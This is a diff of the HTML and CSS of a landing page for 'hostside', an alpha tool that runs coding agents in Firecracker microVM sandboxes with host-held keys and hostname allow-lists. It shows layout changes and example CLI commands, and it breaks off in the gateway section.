   .lz .lists input { accent-color: var(--on-card); }
   .lz .lists label:has(input:checked) input { accent-color: var(--ink); }
-  .lz .card :focus-visible, .beat .eg .box:not(.hollow) :focus-visible { outline-color: var(--on-card); }
+  .lz .card :focus-visible, .term:not(.vm) :focus-visible { outline-color: var(--on-card); }
   .lz .lists label:has(input:checked) :focus-visible { outline-color: var(--ink); }
-  .lz .card button.reset { all: unset; cursor: pointer; align-self: flex-start; font-size: 12.5px; text-decoration: underline; text-underline-offset: 3px; }
+  .lz .card button.reset { all: unset; cursor: pointer; align-self: flex-start; font-size: 13.5px; text-decoration: underline; text-underline-offset: 3px; }
   .lz .card button.reset[hidden] { display: none; }
   .lz .card button.reset:focus-visible { outline: 2px solid var(--on-card); outline-offset: 3px; }
   .lz #lz-revoke:disabled { cursor: default; }
@@ -278,14 +530,15 @@
 
   /* tables and lists in the plain sections */
   .tbl { overflow-x: auto; }
-  table { border-collapse: collapse; width: 100%; font-size: 15.5px; line-height: 1.5; }
+  table { border-collapse: collapse; width: 100%; font-size: 15.5px; line-height: 1.45; }
   th, td { text-align: left; vertical-align: top; padding: 16px 22px 17px 0; border-top: 1px solid var(--rule); font-weight: 400; }
   thead th { border-top: 0; font-weight: 700; padding-top: 0; }
   thead th.lite { font-weight: 300; }
   .matrix { min-width: 780px; }
   .matrix tbody th { color: var(--muted); width: 23%; }
   .matrix td { color: var(--muted); width: 23%; }
-  .matrix .us { background: var(--ground); color: var(--ink); padding-left: 20px; width: 31%; }
+  .matrix thead th { padding-top: 16px; }
+  .matrix .us { background: var(--ground); color: var(--ink); padding-left: 20px; padding-right: 20px; width: 31%; }
   .matrix thead .us { padding-top: 16px; }
   .matrix td.lost { font-weight: 300; }
   .meets { min-width: 640px; }
@@ -305,46 +558,142 @@
   .fit li b { display: block; color: var(--ink); font-weight: 700; }
   .fit .not li b { font-weight: 400; }
 
+  /* phones: the header folds in two, the story stacks, the tables turn over as cards, the diagram becomes a list */
   @media (max-width: 700px) {
-    .top .what { max-width: 47%; font-size: 13px; } .top nav { gap: 4px 12px; font-size: 13px; max-width: 46%; flex-wrap: wrap; justify-content: flex-end; align-content: flex-start; }
-    .story .beat.pair > .eg:first-child { align-items: flex-start; }
-    .story .pair { grid-template-columns: minmax(0, 1fr); gap: 0; padding-top: 0; }
-    .story .pair > * { position: relative; z-index: 2; justify-self: stretch; max-width: none; text-align: left; align-items: flex-start; background: var(--paper); padding: 12px 18px; }
-    .story .pair > .txt { order: -1; border-top: 5px solid var(--wall-c); padding-top: 16px; }
+    .top { position: relative; z-index: 2; gap: 8px 14px; padding-top: 14px; padding-bottom: 14px; background: var(--paper); }
+    .top nav { gap: 4px 14px; font-size: 14px; }
+    .top .out { font-size: 14px; }
+    .intro-wrap { padding: 4px 14px 20px; }
+    .intro { align-items: flex-start; padding: 20px 18px 22px; text-align: left; border-radius: 12px; }
+    .cta { justify-content: flex-start; }
+    /* on phones the hero keeps the wall; the story stacks full-width so terminals and config stay readable */
+    .story { position: relative; z-index: 2; background: var(--paper); --lane-w: 0%; gap: 40px; padding: 36px 18px 64px; }
+    .story > .shard { display: none; }
+    .story .pair { grid-template-columns: minmax(0, 1fr); gap: 18px; }
+    .story .pair > :first-child, .story .pair > :nth-child(2), .beat.drive > :first-child, .beat.drive > :nth-child(2), .beat.fetch > :first-child, .beat.fetch > :nth-child(2), .beat.ask > :first-child, .beat.ask .ask-r, .beat.ask .ask-r .eg, .beat:where(.no) > :first-child, .beat:where(.no) > :nth-child(2) { margin: 0; }
+    .story .pair > :not(.lane) { padding: 0; text-align: left; align-items: flex-start; justify-self: stretch; }
+    .story .beat .txt { padding: 0; max-width: none; }
+    .story .pair > .txt { order: -1; }
+    .beat .eg, .beat.fetch .eg, .beat.ask .eg, .beat.ask .eg:first-child, .beat.ask .ask-r, .beat.ask .ask-r .eg, .beat:where(.no) .eg { width: 100%; }
+    .beat.drive, .beat.ask { align-items: stretch; }
+    .beat.ask .ask-r { order: -1; gap: 18px; }
+    .beat h2 { font-size: 26px; margin-bottom: 10px; }
+    .beat p { font-size: 15.5px; }
+    .term { border-radius: 9px; }
+    .exs { font-size: 13px; }
+    .exs-track, .js .flip .ex { padding: 14px 16px 16px; }
+    .exnav, .beat.ask .exnav { font-size: 12.5px; gap: 0 10px; padding: 6px 14px 0; }
+    .hb-wire.w2 span { top: -24px; bottom: auto; }
+    .hb-wire.w3 { margin-top: 26px; }
+    .caps, .beat .eg .note { font-size: 13.5px; }
+    /* your box on a phone: top to bottom, the wires turned, a tap explaining a program below it */
+    .hb { padding: 28px 14px 16px; }
+    .hb-grid { grid-template-columns: minmax(0, 1fr); }
+    .hb-you, .hb-progs, .hb-vms, .hb-wire { grid-row: auto; grid-column: 1; }
+    .hb-wire { width: 2px; height: 48px; margin: 26px auto 6px; }
+    .hb-wire::after { right: auto; left: -5px; top: auto; bottom: -1px; border: 6px solid transparent; border-bottom: 0; border-top: 9px solid var(--ink); }
+    .hb-wire.back { display: none; }
+    .hb-wire.w2, .hb-wire.w3 { align-self: center; margin-bottom: 6px; }
+    .hb-wire span { top: -24px; left: 50%; transform: translateX(-50%); width: max-content; max-width: 260px; white-space: normal; text-align: center; }
+    .hb-progs { grid-template-columns: minmax(0, 1fr) 16px minmax(0, 1fr); margin-top: 6px; }
+    .hb-vwire { height: 34px; }
+    .hb-vwire span { left: 50%; top: 50%; transform: translate(-50%, -50%); background: var(--paper); padding: 1px 5px; font-size: 11px; }
+    .hb-vms { margin-top: 6px; }
+    .cfg-bar { padding: 9px 14px 8px; }
+    .cfg { font-size: 12px; padding: 8px 10px 12px; }
+    .cfg-row { grid-template-columns: 4em minmax(0, 1fr); gap: 6px; }
     .lane { display: none; }
+    .sheet { padding: 28px 18px 44px; border-radius: 0; border-left: 0; border-right: 0; }
+    .sheet.what { padding-top: 34px; }
+    .bar .out .fb { display: none; }
+    .shard { opacity: .6; }
     .cols, .facts { grid-template-columns: minmax(0, 1fr); }
-    .ledger li { grid-template-columns: 16px minmax(0, 1fr); } .ledger span { grid-column: 2; }
+    .ledger li { grid-template-columns: 16px minmax(0, 1fr); } .ledger span, .ledger .d { grid-column: 2; }
+    .tbl { overflow: visible; }
+    .plain > .sec + .sec { margin-top: 40px; }
+    .matrix, .meets, .matrix tbody, .meets tbody, .matrix tr, .meets tr, .matrix th, .meets th, .matrix td, .meets td { display: block; min-width: 0; width: auto; }
+    .matrix thead, .meets thead { position: absolute; width: 1px; height: 1px; overflow: hidden; clip-path: inset(50%); white-space: nowrap; }
+    .matrix tr, .meets tr { border: 1px solid var(--rule); padding: 14px 16px 0; margin-bottom: 12px; }
+    .matrix tbody th, .meets td:first-child { border: 0; padding: 0 0 10px; color: var(--ink); font-weight: 700; }
+    .matrix tbody th { width: auto; }
+    .matrix td { border-top: 1px solid var(--rule); padding: 10px 0 12px; }
+    .matrix td::before { content: attr(data-label); display: block; margin-bottom: 2px; font: 400 12.5px/1.35 var(--mono); color: var(--muted); }
+    .matrix .us { width: auto; margin: 2px -16px 0; padding: 12px 16px 14px; border-top: 0; }
+    .matrix .us::before { color: var(--ink); font-weight: 700; }
+    .meets td:first-child { width: auto; }
+    .meets td code { white-space: normal; overflow-wrap: anywhere; }
+    .meets td:last-child { border-top: 0; padding: 0 0 14px; }
+    .meets td:last-child::before { content: "On the host"; display: block; margin-bottom: 3px; font: 400 12.5px/1.35 var(--mono); color: var(--muted); }
+    .lz-wrap { overflow: visible; border: 0; }
+    .lz { display: flex; flex-direction: column; min-width: 0; background: none; }
+    .lz > .hd, .lz > .w, .lz > .ln { display: none; }
+    .lz > .c, .lz .c.v, .lz .c.o { padding: 0; width: 100%; }
+    .lz .r2.v { order: 1; } .lz .r2.h { order: 2; }
+    .lz .r3.v { order: 3; } .lz .r3.h { order: 4; } .lz .r3.o { order: 5; }
+    .lz .r4.v { order: 6; } .lz .r4.h { order: 7; } .lz .r4.o { order: 8; }
+    .lz .r5.v { order: 9; } .lz .r5.h { order: 10; }
+    .lz .r3.v, .lz .r4.v, .lz .r5.v { margin-top: 30px; padding-top: 22px; border-top: 1px solid var(--rule); }
+    .lz .h, .lz .o { margin-top: 22px; }
+    .lz .h::before, .lz .o::before { content: ""; position: absolute; left: 22px; top: -22px; width: 3px; height: 22px; background: var(--c, var(--rule)); }
+    .lz .arr-l::after, .lz .arr-r::before { display: none; }
+    .lz .port { position: static; display: flex; align-items: baseline; gap: 10px; margin-bottom: 8px; }
+    .lz .port small { position: static; }
+    .lz .c.o { padding-left: 0; padding-right: 0; }
+    .lz .c.o .node { margin-right: 0; padding: 12px 14px 13px; }
+    .lz .c.v .node { margin-left: 0; }
   }
   @media (prefers-reduced-motion: reduce) {
-    .beat h2, .beat p, .js .lane, .js .ex, .js .ex:not(.on) { transition: none; }
+    .beat h2, .beat p, .js .beat .txt, .js .beat .eg, .js .lane, .js .lane em, .js .sec .sheet, .js .flip .exs-track, .js .flip .ex, .js .cap, .js .cap.on, .exnav .exbar, .exs, .bar, .bar.on, .bar .bar-ind, .blk, .cfg-hdr, .cfg-chev, .blk .body, .bin, .hb-vm, .window li, .page a, .page button, .page .btn, .page .exnav button, .lz .lists label, .lz .lists .a, .lz .ln, .lz .node, .lz .sees, .bar .secs a { transition: none; }
+    .window { height: var(--row); margin-top: 0; -webkit-mask-image: none; mask-image: none; }
+    .window ul { margin-top: 0; }
+    .js .beat:not(.seen) .txt, .js .beat:not(.seen) .eg, .js .sec:not(.seen) .sheet { opacity: 1; transform: none; }
+    .swap, .lz .rv { animation: none; }
     .b-shards polygon { animation: none; }
   }
 </style>
 </head>
 <body>
 
-<div class="page">
+<div class="page" id="top">
+<svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false"><defs>
+  <symbol id="m-fan-b" viewBox="0 0 1400 1000"><polygon points="0,120 1120,250 0,560" opacity=".036"/><polygon points="0,300 1200,510 0,770" opacity=".032"/><polygon points="0,460 900,740 0,920" opacity=".028"/></symbol>
+  <symbol id="m-fan-a" viewBox="0 0 1400 1000"><polygon points="0,80 640,165 0,410" opacity=".062"/><polygon points="0,175 880,320 0,555" opacity=".056"/><polygon points="0,280 990,500 0,700" opacity=".062"/><polygon points="0,400 845,680 0,840" opacity=".054"/><polygon points="0,535 590,825 0,940" opacity=".048"/></symbol>
+</defs></svg>
+<nav class="bar" aria-label="Sections" hidden>
+  <a class="wm" href="#top"><b>host</b><i>side</i></a>
+  <button type="button" class="cur" aria-expanded="false" aria-controls="secs">Sections</button>
+  <ol class="secs" id="secs">
+    <li><a href="#how" data-label="How it works">How it works</a></li>
+    <li><a href="#what" data-label="What it is">What it is</a></li>
+    <li><a href="#lanes" data-label="Three channels">Three channels</a></li>
+    <li><a href="#meets" data-label="Hostile code">Hostile code</a></li>
+    <li><a href="#run" data-label="Try it">Try it</a></li>
+    <li><a href="#fit" data-label="When it fits">When it fits</a></li>
+    <li><a href="#compare" data-label="Alternatives">Alternatives</a></li>
+    <li><a href="#proven" data-label="Status">Status</a></li>
+  </ol>
+  <div class="out"><a href="./docs/index.html">Docs</a><a class="fb" href="https://github.com/storkme/hostside/issues/new/choose">Feedback</a><a href="https://github.com/storkme/hostside"><svg class="gh" viewBox="0 0 16 16" aria-hidden="true"><path d="M 8 0 c 4.42 0 8 3.58 8 8 a 8.013 8.013 0 0 1 -5.45 7.59 c -.4 .08 -.55 -.17 -.55 -.38 0 -.27 .01 -1.13 .01 -2.2 0 -.75 -.25 -1.23 -.54 -1.48 1.78 -.2 3.65 -.88 3.65 -3.95 0 -.88 -.31 -1.59 -.82 -2.15 .08 -.2 .36 -1.02 -.08 -2.12 0 0 -.67 -.22 -2.2 .82 -.64 -.18 -1.32 -.27 -2 -.27 -.68 0 -1.36 .09 -2 .27 -1.53 -1.03 -2.2 -.82 -2.2 -.82 -.44 1.1 -.16 1.92 -.08 2.12 -.51 .56 -.82 1.28 -.82 2.15 0 3.06 1.86 3.75 3.64 3.95 -.23 .2 -.44 .55 -.51 1.07 -.46 .21 -1.61 .55 -2.33 -.66 -.15 -.24 -.6 -.83 -1.23 -.82 -.67 .01 -.27 .38 .01 .53 .34 .19 .73 .9 .82 1.13 .16 .45 .68 1.31 2.69 .94 0 .67 .01 1.3 .01 1.49 0 .21 -.15 .45 -.55 .38 A 7.995 7.995 0 0 1 0 8 c 0 -4.42 3.58 -8 8 -8 Z"/></svg>GitHub</a></div>
+</nav>
 <main>
 <div class="walled">
   <div class="wall"></div>
 
   <header class="open">
     <div class="bg" aria-hidden="true">
-      <svg class="b-bricks"><defs><pattern id="bk" width="220" height="136" patternUnits="userSpaceOnUse"><path d="M0 .5H220M0 68.5H220M.5 0V68M110.5 68V136" fill="none" stroke="currentColor" stroke-width="1.25"/></pattern></defs><rect width="100%" height="100%" fill="url(#bk)" opacity=".15"/></svg>
-      <svg class="b-contours" fill="none" stroke="currentColor" stroke-width="1.25" opacity=".17"></svg>
       <svg class="b-shards" viewBox="0 0 1400 1000" preserveAspectRatio="none" fill="currentColor"><polygon points="0,0 1500,0 0,300" opacity=".05"/><polygon points="0,0 1050,0 0,640" opacity=".05" style="--d: .18s"/><polygon points="0,0 620,0 0,1000" opacity=".05" style="--d: .36s"/></svg>
     </div>
     <svg class="art l" viewBox="0 0 410 500" aria-hidden="true" fill="currentColor"><polygon opacity=".075" points="205,16 404.2,131 205,246 5.8,131"/><polygon opacity=".12" points="5.8,131 205,246 205,476 5.8,361"/><polygon opacity=".045" points="205,246 404.2,131 404.2,361 205,476"/><polygon opacity=".085" points="224.9,264.4 384.3,172.4 384.3,189.7 224.9,281.6"/><polygon opacity=".085" points="224.9,301.2 384.3,209.2 384.3,226.4 224.9,318.4"/><polygon opacity=".085" points="224.9,338 384.3,246 384.3,263.2 224.9,355.2"/><polygon opacity=".085" points="224.9,374.8 384.3,282.8 384.3,300 224.9,392"/><polygon opacity=".085" points="224.9,411.6 384.3,319.6 384.3,336.9 224.9,428.9"/></svg>
     <svg class="art r" viewBox="0 0 500 340" aria-hidden="true" fill="none" stroke="currentColor" stroke-width="1.3" stroke-linejoin="round"><path opacity=".3" d="M197 50.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM167.6 67.6l29.4 17l29.4 -17M197 84.6v34M91 111.8l29.4 17v34l-29.4 17l-29.4 -17v-34zM61.6 128.8l29.4 17l29.4 -17M91 145.8v34M303 50.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM273.6 67.6l29.4 17l29.4 -17M303 84.6v34M197 111.8l29.4 17v34l-29.4 17l-29.4 -17v-34zM167.6 128.8l29.4 17l29.4 -17M197 145.8v34M91 173l29.4 17v34l-29.4 17l-29.4 -17v-34zM61.6 190l29.4 17l29.4 -17M91 207v34M356 81.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM326.6 98.2l29.4 17l29.4 -17M356 115.2v34M303 111.8l29.4 17v34l-29.4 17l-29.4 -17v-34zM273.6 128.8l29.4 17l29.4 -17M303 145.8v34M197 173l29.4 17v34l-29.4 17l-29.4 -17v-34zM167.6 190l29.4 17l29.4 -17M197 207v34M144 203.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM114.6 220.6l29.4 17l29.4 -17M144 237.6v34M356 142.4l29.4 17v34l-29.4 17l-29.4 -17v-34zM326.6 159.4l29.4 17l29.4 -17M356 176.4v34M303 173l29.4 17v34l-29.4 17l-29.4 -17v-34zM273.6 190l29.4 17l29.4 -17M303 207v34M197 234.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM167.6 251.2l29.4 17l29.4 -17M197 268.2v34M409 173l29.4 17v34l-29.4 17l-29.4 -17v-34zM379.6 190l29.4 17l29.4 -17M409 207v34M303 234.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM273.6 251.2l29.4 17l29.4 -17M303 268.2v34M250 264.8l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 281.8l29.4 17l29.4 -17M250 298.8v34"/><path opacity=".22" stroke-dasharray="3 4" d="M144 81.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM114.6 98.2l29.4 17l29.4 -17M144 115.2v34M250 81.2l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 98.2l29.4 17l29.4 -17M250 115.2v34M250 203.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM220.6 220.6l29.4 17l29.4 -17M250 237.6v34M356 203.6l29.4 17v34l-29.4 17l-29.4 -17v-34zM326.6 220.6l29.4 17l29.4 -17M356 237.6v34"/></svg>
+    <div class="sky">
     <div class="top">
-      <p class="what">Sandboxes for coding agents, on a host you run. Built on Firecracker.</p>
-      <nav aria-label="Main"><a href="#why">Why</a><a href="#run">Run it</a><a href="#proven">Status</a><a href="./channels.html">Docs</a><a href="./security.html">Security</a></nav>
+      <nav aria-label="Main"><a href="#what">What it is</a><a href="#run">Run it</a><a href="#proven">Status</a><a href="./docs/index.html">Docs</a><a href="./docs/security.html">Security</a></nav>
+      <a class="out" href="https://github.com/storkme/hostside"><svg class="gh" viewBox="0 0 16 16" aria-hidden="true"><path d="M 8 0 c 4.42 0 8 3.58 8 8 a 8.013 8.013 0 0 1 -5.45 7.59 c -.4 .08 -.55 -.17 -.55 -.38 0 -.27 .01 -1.13 .01 -2.2 0 -.75 -.25 -1.23 -.54 -1.48 1.78 -.2 3.65 -.88 3.65 -3.95 0 -.88 -.31 -1.59 -.82 -2.15 .08 -.2 .36 -1.02 -.08 -2.12 0 0 -.67 -.22 -2.2 .82 -.64 -.18 -1.32 -.27 -2 -.27 -.68 0 -1.36 .09 -2 .27 -1.53 -1.03 -2.2 -.82 -2.2 -.82 -.44 1.1 -.16 1.92 -.08 2.12 -.51 .56 -.82 1.28 -.82 2.15 0 3.06 1.86 3.75 3.64 3.95 -.23 .2 -.44 .55 -.51 1.07 -.46 .21 -1.61 .55 -2.33 -.66 -.15 -.24 -.6 -.83 -1.23 -.82 -.67 .01 -.27 .38 .01 .53 .34 .19 .73 .9 .82 1.13 .16 .45 .68 1.31 2.69 .94 0 .67 .01 1.3 .01 1.49 0 .21 -.15 .45 -.55 .38 A 7.995 7.995 0 0 1 0 8 c 0 -4.42 3.58 -8 8 -8 Z"/></svg>GitHub</a>
     </div>
     <h1 class="mark pair" aria-label="hostside, alpha"><span class="host">host</span><span class="side">side<span class="alpha">alpha</span></span></h1>
     <div class="window" aria-hidden="true">
       <div class="pair">
-        <div class="col"><span class="ghost">host</span><ul><li>keys</li><li>rules</li><li>quotas</li><li>connectors</li><li>grants</li><li>hostnames</li><li>records</li><li>killswitch</li></ul></div>
-        <div class="col"><span class="ghost">side</span><ul><li>run code</li><li><code>sudo</code></li><li>clone a repo</li><li><code class="long"><span class="wide">npm install questionable-legacy-dependencies</span><span class="narrow">npm i questionable-deps</span></code></li><li>run tests</li><li>push a branch</li><li>open a PR</li><li>call a model</li><li>use tools</li><li>break things</li></ul></div>
+        <div class="col"><span class="ghost">host</span><ul><li>keeps the keys</li><li>writes the rules</li><li>lists the hostnames</li><li>mints the tokens</li><li>checks every call</li><li>sets the quotas</li><li>keeps the audit</li><li>holds the killswitch</li></ul></div>
+        <div class="col"><span class="ghost">side</span><ul><li>runs untrusted code</li><li>clones a repo</li><li>installs packages</li><li>runs the tests</li><li><span>uses <code>sudo</code></span></li><li>pushes a branch</li><li>opens a PR</li><li>calls a model</li><li>runs MCP tools</li><li>breaks its own VM</li></ul></div>
       </div>
     </div>
     <div class="lead beat seen pair">
@@ -357,60 +706,210 @@
         <p>One <b>Firecracker microVM</b> per task: root, a disk, a toolchain. <b>No NIC. No keys</b>, unless you put one there.</p>
       </div>
     </div>
+
+    <div class="intro-wrap">
+    <div class="intro">
+      <p class="sub">Let an agent work on code you don't trust: a cloned repository, a dependency's install script, a patch from a stranger. It runs in a machine that holds <b>no key</b> and reaches <b>only what you listed</b>.</p>
+      <p class="cta"><a class="btn" href="./docs/quickstart.html">Get started</a><a class="btn ghost" href="https://github.com/storkme/hostside">Source on GitHub</a></p>
+      <p class="meta">Self-hosted · Linux with KVM · Open source, Apache-2.0 or MIT</p>
+      <p class="wip"><span class="tag">alpha</span> A work in progress: the API, the config and the docs still change. See <a href="#proven">what is proven so far</a>.</p>
+    </div>
+    </div>
+    </div>
   </header>
 
-  <div class="story">
+  <div class="story" id="how">
+    <div class="shard r top-r" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+    <div class="shard l mid-l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
     <section class="beat pair drive">
-      <div class="txt hostv">
+      <div class="eg">
+      <b class="lbl"><svg class="ico" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="M4.5 6.5l2.5 2-2.5 2M8.5 10.5h3"/></svg>Your tooling <em>on the host</em></b>
+      <div class="term flip">
+        <div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
+        <div class="exs">
+          <div class="ex" data-t="run" data-ico="play">
+            <div class="line">hostside run sw-dev-1 -- cargo test</div>
+            <div class="out ok">test result: <b>ok</b>. 42 passed; 0 failed</div>
+          </div>          <div class="ex" data-t="ls" data-ico="list">
+            <div class="line">hostside ls</div>
+            <div class="out tbl-out"><b>NAME       STATUS    PROFILE   KEPT  TASK</b>
+sw-dev-1   running   deny-all  yes   review
+sw-dev-2   stopped   deny-all  yes   bench</div>
+          </div>          <div class="ex" data-t="shell" data-ico="term">
+            <div class="line">hostside shell sw-dev-1</div>
+            <div class="line">hostside shell sw-dev-1 --sudo -- htop</div>
+          </div>          <div class="ex" data-t="detach" data-ico="clock">
+            <div class="line">id=$(hostside run sw-dev-1 --detach -- make -j2)</div>
+            <div class="line">hostside logs sw-dev-1 "$id" --tail 4K</div>
+          </div>          <div class="ex" data-t="cp" data-ico="file">
+            <div class="line">hostside cp ./src sw-dev-1:/work/sandbox/</div>
+            <div class="line">hostside cp sw-dev-1:coverage/report.txt .</div>
+          </div>          <div class="ex" data-t="forward" data-ico="plug">
+            <div class="line">hostside forward sw-dev-1 8080</div>
+          </div>          <div class="ex" data-t="keep" data-ico="disk">
+            <div class="line">box=$(hostside new --task review --keep)</div>
+            <div class="line">hostside stop sw-dev-1 &amp;&amp; hostside resume sw-dev-1</div>
+          </div>
+        </div>
+      </div>
+      <div class="caps">
+        <p class="cap on" data-t="run">Runs in its own kernel. stdout and stderr stream back to yours; <code>run</code> exits with the command's status.</p>
+        <p class="cap" data-t="ls">List running and kept sandboxes across your agent, like <code>docker ps</code>. Use <code>show</code> for full limits and grants.</p>
+        <p class="cap" data-t="shell">An interactive shell in the sandbox, like <code>ssh</code>. <code>--sudo</code> for root.</p>
+        <p class="cap" data-t="detach">Runs on after you hang up. Wait on it, read its logs or kill it, by id.</p>
+        <p class="cap" data-t="cp">Files in as one tar.gz, directories and all. One file out.</p>
+        <p class="cap" data-t="forward">A local port whose every connection is a stream to a port or a socket in the VM.</p>
+        <p class="cap" data-t="keep">A kept sandbox keeps its workspace between sessions.</p>
+      </div>
+      </div>
+      <div class="txt sidev">
         <h2>You <b>drive</b> it.</h2>
         <p><code>POST /v1/sandboxes</code>, then commands and files over <b>a Unix socket</b>. The VM <b>can't call back</b>.</p>
       </div>
-      <div class="eg"><div class="box hollow flip">
-        <b>In the VM</b>
-        <div class="exs">
-          <div class="ex on"><span class="mono k">POST …/commands</span><span class="mono m">cargo test</span><span class="d">Runs in its own kernel. Root with <span class="mono">"sudo": true</span>. Output streams back.</span></div>
-          <div class="ex"><span class="mono k">POST …/commands</span><span class="mono m">"detach": true</span><span class="d">Runs on after you hang up. Wait on it, read its logs or kill it, by id.</span></div>
-          <div class="ex"><span class="mono k">PUT …/files</span><span class="mono m">a tar.gz body</span><span class="d">Files in. <span class="mono">GET …/files?path=</span> reads one back out.</span></div>
-          <div class="ex"><span class="mono k">POST …/stream?port=8080</span><span class="mono m">Upgrade: sb-stream</span><span class="d">A raw two-way byte stream to a port or a Unix socket in the VM.</span></div>
-          <div class="ex"><span class="mono k">POST …/stop</span><span class="mono m">POST …/resume</span><span class="d">A persistent sandbox keeps its workspace between sessions.</span></div>
-        </div>
-      </div></div>
-      <i class="lane"><em class="a">your tooling</em><em class="b">vsock 2500</em></i>
+      <i class="lane"><em class="b">vsock 2500</em></i>
     </section>
 
     <section class="beat pair fetch">
-      <div class="eg"><div class="box flip">
-        <b>Fetch proxy</b>
+      <div class="eg">
+      <b class="lbl"><svg class="ico" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="8" cy="8" r="6"/><path d="M2.2 8h11.6M8 2a9 9 0 0 1 0 12M8 2a9 9 0 0 0 0 12"/></svg>Fetch proxy <em>on the host</em></b>
+      <div class="term flip">
+        <div class="chrome" aria-hidden="true"><i></i><i></i><i></i></div>
         <div class="exs">
-          <div class="ex on" data-a="registry.npmjs.org"><span class="mono m">deps-npm</span><span class="mono">registry.npmjs.org</span><span class="d">Enough for <span class="mono">npm ci</span>.</span></div>
-          <div class="ex" data-a="static.crates.io"><span class="mono m">deps-rust</span><span class="mono">index.crates.io, static.crates.io</span><span class="d">Enough for <span class="mono">cargo build</span>.</span></div>
-          <div class="ex" data-a="files.pythonhosted.org"><span class="mono m">deps-py</span><span class="mono">pypi.org, files.pythonhosted.org</span><span class="d">Enough for <span class="mono">pip install</span>.</span></div>
-          <div class="ex" data-a="github.com"><span class="mono m">github</span><span class="mono">github.com</span><span class="d">Enough for <span class="mono">git clone --depth 1</span>.</span></div>
-          <div class="ex" data-a=""><span class="mono m">deny-all</span><span class="mono">no hostnames</span><span class="d">The default. Any name gets <span class="mono">403 Forbidden</span>.</span></div>
+          <div class="ex" data-t="deps-npm" data-a="registry.npmjs.org" data-ico="pkg">
+            <div class="line">box=$(hostside new --profile deps-npm)</div>
+            <div class="line">hostside run "$box" -- npm ci</div>
+          </div>          <div class="ex" data-t="deps-rust" data-a="static.crates.io" data-ico="pkg">
+            <div class="line">box=$(hostside new --profile deps-rust)</div>
+            <div class="line">hostside run "$box" -- cargo build</div>
+          </div>          <div class="ex" data-t="deps-py" data-a="files.pythonhosted.org" data-ico="pkg">
+            <div class="line">box=$(hostside new --profile deps-py)</div>
+            <div class="line">hostside run "$box" -- pip install</div>
+          </div>          <div class="ex" data-t="github" data-a="github.com" data-ico="git">
+            <div class="line">box=$(hostside new --profile github)</div>
+            <div class="line">hostside run "$box" -- git clone --depth 1 https://github.com/example-org/example-repo</div>
+          </div>          <div class="ex" data-t="deny-all" data-a="" data-ico="lock" data-tone="lock">
+            <div class="line">hostside profile "$box" deny-all</div>
+          </div>
         </div>
-      </div><span>Example lists. You write your own. The proxy reads the hostname, never the TLS.</span></div>
+      </div>
+      <div class="caps">
+        <p class="cap on" data-t="deps-npm"><span class="mono">registry.npmjs.org</span>. Enough for <code>npm ci</code>.</p>
+        <p class="cap" data-t="deps-rust"><span class="mono">index.crates.io, static.crates.io</span>. Enough for <code>cargo build</code>.</p>
+        <p class="cap" data-t="deps-py"><span class="mono">pypi.org, files.pythonhosted.org</span>. Enough for <code>pip install</code>.</p>
+        <p class="cap" data-t="github"><span class="mono">github.com</span>. Enough for a shallow clone.</p>
+        <p class="cap" data-t="deny-all">The default, and the way back: nothing allowed, DNS included. Any request gets <code>403 Forbidden</code>.</p>
+      </div>
+      <span class="note">Example lists. You write your own. The proxy reads the hostname, never the TLS.</span>
+      </div>
       <div class="txt sidev">
         <h2>It can <b>fetch</b>.</h2>
-        <p>TLS to hostnames on <b>a list you wrote</b>. <b>Default list: none.</b> An open list closes after <b>15 min</b> unless you set another time.</p>
+        <p>TLS to hostnames on <b>a list you wrote</b>. <b>Default list: none.</b> An open list closes after <b>about 15 min</b> unless you set another time.</p>
       </div>
-      <i class="lane"><em class="a">registry.npmjs.org</em><em class="b">vsock 1080</em></i>
+      <i class="lane"><em class="b">vsock 1080</em></i>
     </section>
 
     <section class="beat pair ask">
-      <div class="eg"><div class="box flip">
-        <b>Gateway</b>
-        <div class="exs">
-          <div class="ex on"><span class="mono m">git.push</span><span class="mono">git push origin HEAD:bot/fix-123</span><span class="d">Repository and branch prefix, checked ref by ref.</span><span class="st full">Checked against real GitHub</span></div>
-          <div class="ex"><span class="mono m">git.fetch</span><span class="mono">git clone cap::github/example-org/example-repo</span><span class="d">A token for that one repository. None in the VM.</span><span class="st full">Checked against real GitHub</span></div>
-          <div class="ex"><span class="mono m">github.pr</span><span class="mono">POST /call/github.pr/repos/o/r/pulls</span><span class="d">The head must be a branch the grant allows. No merge.</span><span class="st half">Against a stand-in</span></div>
-          <div class="ex"><span class="mono m">model.messages</span><span class="mono">ANTHROPIC_BASE_URL=…/call/model.messages</span><span class="d">The host attaches the key. The VM holds a dummy.</span><span class="st half">Against a stand-in</span></div>
-          <div class="ex"><span class="mono m">tools.mcp</span><span class="mono">"url": "…/call/tools.mcp/mcp"</span><span class="d">An MCP server you configured, called by the host.</span><span class="st half">Against a stand-in</span></div>
-          <div class="ex"><span class="mono m">notes.read</span><span class="mono">curl … http://cap/call/notes.read/notes/today</span><span class="d">Your own tool: an HTTP server on a Unix socket, a menu entry and a grant.</span><span class="st">Yours to add</span></div>
+      <div class="eg">
